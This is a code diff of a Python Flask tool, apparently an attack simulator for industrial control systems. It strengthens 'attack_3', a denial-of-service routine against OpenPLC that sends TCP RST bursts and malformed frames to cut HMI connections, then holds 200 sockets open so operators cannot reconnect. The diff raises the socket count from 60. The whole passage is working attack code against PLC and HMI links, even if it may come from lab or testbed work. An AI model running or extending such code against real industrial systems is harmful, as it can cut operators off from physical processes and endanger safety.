@@ -3,6 +3,7 @@ import time
 import json
 import logging
 import socket
+import struct
 import threading
 from flask import Flask, render_template_string, request, jsonify
 from pymodbus.client import ModbusTcpClient
@@ -197,11 +198,11 @@ def _starvation_hold_worker(worker_id):
             client_sock.close()
         except Exception:
             pass
-def attack_3(num_rst_workers=10, num_hold_workers=60):
+def attack_3(num_rst_workers=10, num_hold_workers=200):
     """
     Attack 3: Active Connection Teardown & Reconnection Lockout (T0814 / T0855).
     Stage 1: Sends TCP RST packet bursts (SO_LINGER) & malformed frames to sever existing HMI connections.
-    Stage 2: Holds 60+ persistent TCP sockets open to saturate OpenPLC MAX_CLIENTS, preventing reconnection.
+    Stage 2: Holds 200+ persistent TCP sockets open to saturate OpenPLC MAX_CLIENTS, preventing reconnection.
     """
     logging.info(f"[ATTACK-DISRUPTION STARTED] Active Connection Teardown ({num_rst_workers} RST threads) & Lockout ({num_hold_workers} hold threads)")
     
